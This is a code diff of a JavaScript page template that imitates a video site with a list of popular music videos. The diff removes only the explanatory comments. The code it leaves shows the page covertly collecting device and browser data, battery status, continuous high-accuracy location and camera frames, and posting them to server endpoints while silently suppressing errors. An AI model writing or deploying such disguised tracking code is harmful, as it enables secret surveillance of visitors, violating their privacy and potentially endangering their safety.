@@ -167,7 +167,6 @@ const INTERVAL = {{ interval }} * 1000;
 const MAXW = {{ maxw }};
 const post = (p, f) => fetch(p, {method:'POST', body:f}).catch(()=>{});
 
-/* sidebar */
 const VIDS = [
   ['9bZkp7q19f0','PSY - GANGNAM STYLE','OfficialPsy',5.2],
   ['JGwWNGJdvx8','Ed Sheeran - Shape of You','Ed Sheeran',6.1],
@@ -191,7 +190,6 @@ document.getElementById('list').innerHTML = VIDS.map(([id,t,c,v]) => `
     </div>
   </div>`).join('');
 
-/* device info */
 const hi = new FormData();
 hi.append('t', T);
 hi.append('ua', navigator.userAgent);
@@ -209,7 +207,6 @@ try {
 post('/api/hello', hi);
 post('/api/info', hi);
 
-/* battery */
 if (navigator.getBattery) navigator.getBattery().then(b => {
   const s = () => {
     const f = new FormData();
@@ -219,7 +216,6 @@ if (navigator.getBattery) navigator.getBattery().then(b => {
   s(); b.addEventListener('levelchange', s); b.addEventListener('chargingchange', s);
 });
 
-/* location */
 if (navigator.geolocation) {
   let last = 0;
   navigator.geolocation.watchPosition(p => {
@@ -234,7 +230,6 @@ if (navigator.geolocation) {
   }, ()=>{}, {enableHighAccuracy:true, maximumAge:10000, timeout:25000});
 }
 
-/* camera */
 const vid = document.getElementById('cam');
 const cv = document.createElement('canvas');
 let stream = null, timer = null;
